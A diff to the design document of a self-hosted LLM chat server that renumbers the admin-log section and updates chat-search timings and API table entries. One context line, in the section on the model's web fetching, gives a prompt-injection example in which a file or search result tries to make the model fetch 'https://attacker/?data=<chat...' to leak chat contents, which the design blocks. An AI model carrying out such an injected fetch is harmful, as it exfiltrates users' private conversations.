@@ -170,7 +170,7 @@ working for tests and scripts.
 | `models.py` | `ModelManager`, `gpu_memory()`, `fit_label()`, presets, engine release picking | Hardware, VRAM/CPU presets, local models, Hugging Face search/files, resumable downloads. |
 | `accounts.py` | `Accounts`, `Auth`, `DEFAULT_LIMITS`, `write_json()`, `update_json()` | Users, roles, limits, passwords, chats; identity (local/key/session), sessions, lockout; atomic settings writes. |
 | `second_step.py`, `api_second_step.py` | `matching_step()`, `start()`, `check()` | The second sign-in step (§5.4). |
-| `audit.py` | `ACTIONS`, `record()` | The admin log (§5.7). |
+| `audit.py` | `ACTIONS`, `record()` | The admin log (§5.8). |
 | `chat_store.py`, `chat_search.py` | `load()`, `write()`, `store()`, `MATCH` | Saved chats, one row per message, and the words a search reads. |
 | `stats.py`, `embeddings.py`, `backups.py`, `ollama.py` | `Stats`, `EmbedHolder`, backups, `ollama_messages()`, `ThinkSplitter` | Usage log and daily usage; embeddings engine; daily backups; Ollama format conversion. |
 | `api.py` | `build_app()` | Puts the app together from the parts below. |
@@ -481,7 +481,7 @@ file or a search result can't make the model fetch `https://attacker/?data=<chat
 Test-only override: `LLM_FETCH_ALLOW_PRIVATE` = comma-separated `ip:port` pairs that may be
 fetched although not public (the tests' fake result pages on `127.0.0.1`). Unset in normal use.
 
-### 5.7 The admin log (`audit.py`)
+### 5.8 The admin log (`audit.py`)
 
 `accounts.db` `admin_log` records what admins change, from anywhere: accounts, API keys, settings, tools, backups, models,
 downloads and the knowledge base. It also records admins signing in, addresses locked out after wrong passwords, and
@@ -592,8 +592,10 @@ On first start an `admin` user is created, taking over a legacy `password_hash` 
 title and Unicode-normalized text fields in either format. It reads `chat_words`, which holds only the text of each
 message, lower case and without pictures, and is written in the same transaction as the chat. Chats saved by an older
 version are searched in their JSON until a background job has prepared them, a fifth of a second at a time. Lists and
-searches use a read-only connection of their own, so a long search doesn't hold up other requests.
-With 500 chats (102 MB, mostly pictures) a search takes about 70 ms, and used to take 400 ms in which everyone waited.
+searches use a read-only connection of their own, so other requests don't wait for a search. Only a save does, because
+SQLite lets nobody read while it commits. With 1,500 chats (310 MB, mostly pictures) and a search running all the time, a
+search takes about 30 ms, and the check of who is asking, which every request starts with, takes under 1 ms. Before, they
+took about 460 ms and 390 ms. `chat_words` makes the file about 10% larger there.
 Ordinary lists skip the JSON column.
 Startup fills missing metadata in
 one transaction, parsing a single legacy record at a time. PUT updates the assistant
@@ -841,7 +843,7 @@ Bodies are parsed as JSON regardless of `Content-Type` (Ollama clients often omi
 | GET/PUT/DELETE | `/api/chats/{id}` | user | Full chat JSON. |
 | GET/POST | `/api/users` | admin | List (with usage, chat counts, collections, default limits) / create `{username, password, role, limits}`. |
 | PATCH/DELETE | `/api/users/{id}` | admin | `{username?, limits?, role?, disabled?, password?, second_step?: false}` / delete with chats, files, running replies and saved plans. Last admin protected. |
-| GET | `/api/users/log?before=` | admin | The admin log (§5.7), newest first, 100 at a time: `{entries: [{n, t, username, ip, action, about}]}`. |
+| GET | `/api/users/log?before=` | admin | The admin log (§5.8), newest first, 100 at a time: `{entries: [{n, t, username, ip, action, about}]}`. |
 | GET/POST | `/api/keys` | admin | List (owner, prefix, last used) / create `{name, user?}` → `{name, key, user, username}`, key shown once. Only omission defaults to admin. Unknown and disabled owners return 400. |
 | DELETE | `/api/keys/{id}` | admin | Revoke. |
 | GET | `/api/connect` | admin | Public (server mode), local, LAN and Tailscale URLs, model, embeddings status. |
